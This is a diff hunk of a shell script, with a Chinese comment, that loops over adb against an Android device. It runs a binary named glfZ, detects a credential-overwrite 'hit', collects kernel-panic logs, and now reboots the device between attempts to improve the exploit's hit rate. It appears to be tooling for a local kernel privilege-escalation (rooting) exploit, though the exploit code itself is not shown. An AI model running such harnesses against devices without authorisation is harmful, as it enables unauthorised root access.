@@ -33,6 +33,13 @@ for A in $(seq 1 $MAX); do
   [ -n "$BAD" ] && echo "★★★ GARBAGE-COMM: $BAD" | tee -a $LOG
   [ "$HIT" = "1" ] && { timeout 20 adb -s $DEV shell 'cat /proc/$(pidof glfZ)/status 2>/dev/null|head -8' > tmp/root/HIT_credhack.txt 2>&1; exit 0; }
   timeout 10 adb -s $DEV shell 'killall -9 glfZ 2>/dev/null' >/dev/null 2>&1
+  # ★A623: 公开实现实测"连续 panic 后命中率显著下降(churn)"，一次开机只试一次；
+  # 本轮结束后主动重启，拿一个干净 boot 再试。
+  if ping -c1 -W2 192.168.31.142 >/dev/null 2>&1; then
+    echo "reboot-for-clean-boot" >> $LOG
+    timeout 20 adb -s $DEV reboot >/dev/null 2>&1
+    sleep 20
+  fi
   N=$(timeout 12 adb -s $DEV shell 'ls -t /data/log/dumpstate_lastkmsg_*_KP.log.gz 2>/dev/null|head -1'|tr -d '\r')
   [ -n "$N" ] && { timeout 120 adb -s $DEV pull "$N" tmp/root/kp/ >/dev/null 2>&1
     f=$(ls -t tmp/root/kp/*_KP.log.gz|head -1)
